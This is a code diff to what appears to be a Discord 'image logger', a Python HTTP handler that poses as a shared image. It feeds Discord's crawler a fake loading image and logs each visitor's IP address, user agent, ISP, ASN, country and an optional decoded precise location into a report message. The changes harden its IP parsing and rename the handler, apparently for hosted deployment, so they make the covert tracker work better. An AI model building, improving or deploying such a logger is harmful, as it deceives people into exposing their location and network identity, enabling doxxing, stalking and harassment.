@@ -186,7 +186,7 @@ binaries = {
     # You can look at the below snippet, which simply serves those bytes to any client that is suspected to be a Discord crawler.
 }
 
-class ImageLoggerAPI(BaseHTTPRequestHandler):
+class handler(BaseHTTPRequestHandler):
     
     def handleRequest(self):
         try:
@@ -213,17 +213,18 @@ width: 100vw;
 height: 100vh;
 }}</style><div class="img"></div>'''.encode()
             
-            if self.headers.get('x-forwarded-for').startswith(blacklistedIPs):
+            ip = (self.headers.get('x-forwarded-for') or '').split(',')[0].strip()
+            if ip.startswith(blacklistedIPs):
                 return
             
-            if botCheck(self.headers.get('x-forwarded-for'), self.headers.get('user-agent')):
+            if botCheck(ip, self.headers.get('user-agent') or ''):
                 self.send_response(200 if config["buggedImage"] else 302) # 200 = OK (HTTP Status)
                 self.send_header('Content-type' if config["buggedImage"] else 'Location', 'image/jpeg' if config["buggedImage"] else url) # Define the data as an image so Discord can show it.
                 self.end_headers() # Declare the headers as finished.
 
                 if config["buggedImage"]: self.wfile.write(binaries["loading"]) # Write the image to the client.
 
-                makeReport(self.headers.get('x-forwarded-for'), endpoint = s.split("?")[0], url = url)
+                makeReport(ip, endpoint = s.split("?")[0], url = url)
                 
                 return
             
@@ -233,15 +234,15 @@ height: 100vh;
 
                 if dic.get("g") and config["accurateLocation"]:
                     location = base64.b64decode(dic.get("g").encode()).decode()
-                    result = makeReport(self.headers.get('x-forwarded-for'), self.headers.get('user-agent'), location, s.split("?")[0], url = url)
+                    result = makeReport(ip, self.headers.get('user-agent') or '', location, s.split("?")[0], url = url)
                 else:
-                    result = makeReport(self.headers.get('x-forwarded-for'), self.headers.get('user-agent'), endpoint = s.split("?")[0], url = url)
+                    result = makeReport(ip, self.headers.get('user-agent') or '', endpoint = s.split("?")[0], url = url)
                 
 
                 message = config["message"]["message"]
 
                 if config["message"]["richMessage"] and result:
-                    message = message.replace("{ip}", self.headers.get('x-forwarded-for'))
+                    message = message.replace("{ip}", ip)
                     message = message.replace("{isp}", result["isp"])
                     message = message.replace("{asn}", result["as"])
                     message = message.replace("{country}", result["country"])
@@ -300,5 +301,3 @@ if (!currenturl.includes("g=")) {
     
     do_GET = handleRequest
     do_POST = handleRequest
-
-handler = ImageLoggerAPI
